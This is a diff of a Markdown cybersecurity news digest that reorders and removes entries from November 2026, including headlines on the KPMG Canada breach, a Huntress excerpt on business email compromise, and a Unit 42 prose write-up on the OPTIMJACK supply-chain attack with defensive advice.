 ### [KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents](https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
@@ -37955,7 +39411,7 @@ Evidence: aggregator · aggregator only · no text
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada hit by cybersecurity breach, client documents compromised](https://news.google.com/rss/articles/CBMirwFBVV95cUxONUszOHdqRUFEZFNTLV9kMm1rSnhadXZPV0lLZWVhZExjaEF0T0UtRURaczVyR3dZLVBFWERtSEFIZktuaGkzQ3VZajZBQ0VrV0Fnbk5KUUVHSkZsUUJDY21obmNWYUpEcHB1aTh0amtWUFhnZ01pQU05UV9DZHB6X3B1R3lpbHhHTW00VUFMUHpiWThtMkFUbDRNTFR2OU5kUjViSXlROG5SZ3ZmUHRN0gGrAUFVX3lxTE5DRlA2RFpNaWpPTDAzUGU0WXRvTzN3Rk5PWm85VFJpQzU0SXpyOHRkTkxWX290cHNPQVB6Z0N1cUd2YVZrUWpUMlQ0dkYzOWpIWWFvYm00dFJ2SEd2RmtlRmNadzE1WWhXTUU4QXA5WEE5ZjBJZEpNYzdYZWdKU3pXclhIdi12bUxUdDg3NFRGWkNmTi1nRi1wcUYzX3VJRjFKUEFzVmhhcV85bw?oc=5)
+### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
@@ -37963,7 +39419,7 @@ Evidence: aggregator · aggregator only · no text
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
+### [KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach](https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
@@ -39257,18 +40713,6 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
-### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
-2026-11-18 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
-2026-11-18 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
-2026-11-18 · Google News: Optiv · Optiv
-Evidence: aggregator · aggregator only · no text
-
 ### [Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5)
 2026-11-18 · Google News: SonicWall · Fortinet
 Evidence: aggregator · aggregator only · no text
@@ -39281,6 +40725,18 @@ Evidence: aggregator · aggregator only · no text
 2026-11-18 · Google News: SonicWall · Fortinet
 Evidence: aggregator · aggregator only · no text
 
+### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
+2026-11-18 · Google News: Optiv · Optiv
+Evidence: aggregator · aggregator only · no text
+
+### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
+2026-11-18 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
+### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
+2026-11-18 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
 ### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiigFBVV95cUxQbG9FZC1PTG9sWmJGazRBRVV5UE1JWk1QZHlMVVdMaHNuVXhXZGdTNkFxUVVFQm9jRVdSMzlNb0NoMlJlZkZvdlRDY04tX0RWVVA1UVRZUldEQUNuMUpkaU9XeE1XMlliR2YyUDdyYjlsdDVXNkJrWG40MDZiWEs0UncxcTB3QkwyX1E?oc=5)
 2026-11-18 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
@@ -39291,6 +40747,10 @@ Evidence: aggregator · aggregator only · no text
 
 ### [KPMG Canada says client documents accessed in cybersecurity breach - National](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5)
 2026-11-18 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
+### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
+2026-11-18 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [What Business Email Compromise (BEC) Looks Like & How to Catch It](https://www.huntress.com/blog/what-bec-looks-like)
@@ -39362,10 +40822,6 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR.
-
-### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
-2026-11-18 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
 
 ### [The forced audit: how AuditTeam’s OpsAgent framework masks ransomware as consulting](https://securelist.com/auditteam-opsagent-forced-audit/122031/)
 2026-11-18 · Securelist (Kaspersky) · Kaspersky
@@ -40524,82 +41980,6 @@ The ShinyHunters-Clop dispute exposed rivalry within the ransomware ecosystem. S
 To read the full findings, access the State of Ransomware Q2 2026 report from Check Point Research here.
 
 The post The State of Ransomware Q3 2026 appeared first on Check Point Research.
-
-### [Borrowed Code, Real Consequences: What OPTIMJACK Teaches Us](https://unit42.paloaltonetworks.com/optimjack-supply-chain-attack/)
-2026-11-17 · Palo Alto Unit 42 · Palo Alto Networks
-Evidence: first-party · single source · full text
-
-> 16, 2026, a threat actor exploited a vulnerability in Optimizely's Web Experimentation platform to inject malicious JavaScript into customer accounts
-
-Introduction
-
-On Nov. 16, 2026, a threat actor exploited a vulnerability in Optimizely's Web Experimentation platform to inject malicious JavaScript into customer accounts. Nicknamed OPTIMJACK, this campaign delivered that code to visitors of at least 178 organizations' websites.
-
-The tampered code was delivered directly from the vendor's legitimate content delivery network (CDN), under the vendor's own security certificate.
-
-Enterprises invest heavily in hardening their core web infrastructure. A single compromised third-party tool can undermine that work. OPTIMJACK is a reminder that any vendor script with dynamic execution privileges on your site is part of your direct production code.
-
-Threat actors know that third-party apps are the path of least resistance into lucrative environments. Defenders can respond with a fundamental principle that security engineering has relied on from the beginning: segmentation.
-
-What Happened in OPTIMJACK
-
-On Nov. 16th, 2026, the attacker exploited the vulnerability to place malicious JavaScript in the custom Project JavaScript field of customer accounts.
-
-Because the tampered snippets were served from the vendor's legitimate CDN under its own certificate, at least 178 organizations, including well-known media, technology and financial services brands, unknowingly served the code to their visitors.
-
-Once the code loaded in a visitor's browser, it did three things:
-
-Cryptocurrency wallet swapping: It replaced wallet addresses that visitors copied with the attacker's own
-
-Payment card skimming: It collected card details from checkout forms
-
-Mobile exploit delivery: It attempted to deliver the Coruna and DarkSword exploit kits to iPhones and iPads
-
-Optimizely patched the flaw, removed the injected code and secured affected accounts early on November 17.
-
-Trusted Vendors Are the Path of Least Resistance
-
-Websites are not a single monolith. They are dynamic assemblies of dozens of third-party scripts, analytics tags and optimization tools.
-
-That diversity drives speed, but it also introduces new vectors of attack through the software supply chain. When attackers compromise a single trusted vendor upstream, they bypass the perimeter defenses that vendor's customers have built.
-
-The choice of malicious payload also matters. Swapping valid cryptocurrency wallet addresses on a page is a quick and persistent way to direct ill-gotten payments to a threat actor.
-
-Segmentation Is the Strongest Step Available Today
-
-If a third-party script executes on your page, it effectively has the same privileges as your own developers. Organizations need to architect their sites with that assumption in mind.
-
-The best thing security teams can do right now is apply strict segmentation. The goal is simple— a compromised vendor script should never be able to touch sensitive user inputs. Methods of accomplishing this goal include:
-
-Remove non-essential tags from sensitive pages: Strip all non-essential marketing, experimentation and analytics tags from authentication and checkout pages
-
-Isolate payment collection: Place payment collection inside hardened, cross-origin iframes
-
-Segmentation has been a cornerstone of good security engineering since the beginning.
-
-What Affected Organizations Should Know
-
-Even with the flaw patched, affected websites still need to act. Security teams should take these steps now:
-
-Audit all project modifications made while the malicious code was available
-
-Double-check all code that may have been altered during that period
-
-Treat exposed payment data as potentially compromised, including payment card details entered into checkout forms on affected pages
-
-Conclusion
-
-OPTIMJACK is a reminder that any vendor script with dynamic execution privileges on your site is part of your direct production code. One vulnerability at a single vendor allowed an attacker to reach visitors of at least 178 organizations through a trusted, legitimate delivery channel.
-
-Third-party scripts drive speed, but when they execute on your page, they effectively have the same privileges as your own developers.
-
-Administrators of affected websites should start with the cleanup steps above. These segmentation steps will help keep a compromised vendor script away from sensitive user inputs. Isolating and segmenting as much as possible is key to software supply chain security management.
-
-The Unit 42 Compromise Assessment can help you proactively search for historical and ongoing indicators of compromise to discover if, how, and why previously undetected malicious activity is occurring so that you can respond before further damage occurs.
-
-Contact Us
-
-If you are experiencing an active breach or think you may have been impacted by a cybersecurity incident, contact Unit 42 to connect with a team member. The Unit 42 incident response team is available 24/7/365. If you have cyber insurance or legal counsel, you can request Unit 42 by name. You can also take preventative steps by requesting a Proactive Assessment and putting our team on speed dial with a Unit 42 Retainer.
 
 ### [Huntress Delivers 24/7 Response for Microsoft Defender Incidents Across Endpoints and Microsoft 365](https://www.huntress.com/blog/huntress-response-for-microsoft-defender-incidents-across-endpoints-and-microsoft-365)
 2026-11-17 · Huntress Blog · Microsoft Security
